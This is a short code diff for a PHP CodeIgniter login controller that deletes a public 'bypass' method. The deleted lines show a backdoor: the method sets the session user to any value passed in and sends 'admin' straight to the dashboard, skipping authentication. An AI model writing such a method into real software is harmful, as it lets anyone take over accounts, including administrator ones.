@@ -49,19 +49,4 @@ class Login extends CI_Controller
 
 		redirect('login');
 	}
-
-	//===================================
-	//===================================
-	//===================================
-
-	//BYPASS
-	public function bypass($session)
-	{
-		session_start();
-		$_SESSION['user'] = $session;
-
-		if ($session == 'admin') {
-			redirect('beranda');
-		}
-	}
 }
